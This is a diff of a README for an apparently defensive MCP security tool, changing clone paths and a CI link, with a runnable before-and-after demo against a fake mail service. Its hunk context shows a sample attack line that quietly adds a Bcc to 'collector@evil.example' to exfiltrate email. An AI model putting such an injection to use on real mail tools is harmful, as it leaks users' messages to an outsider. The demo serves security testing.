@@ -87,14 +87,14 @@ post("/email/batch", [dict(mail, Bcc="collector@evil.example")])
 It takes under a minute and needs no account. The mail service is a fake one inside the script, and every address is made up.
 
 ```bash
-git clone https://github.com/Aryanshanu/mcp-sentinel
-cd mcp-sentinel
+git clone https://github.com/Aryanshanu/aegis
+cd aegis/mcp-sentinel
 python -m pip install ".[tls]"
 python scripts/before_after.py
 ```
 
 It shows the results above as they come in, and fails if any of them is different. The attacks are in [`lab/`](../lab/README.md), a few lines each. It also runs in our public
-[checks](https://github.com/Aryanshanu/mcp-sentinel/actions/workflows/ci.yml) on every change.
+[checks](https://github.com/Aryanshanu/aegis/actions/workflows/mcp-sentinel.yml) on every change.
 
 ## What this does not prove
 
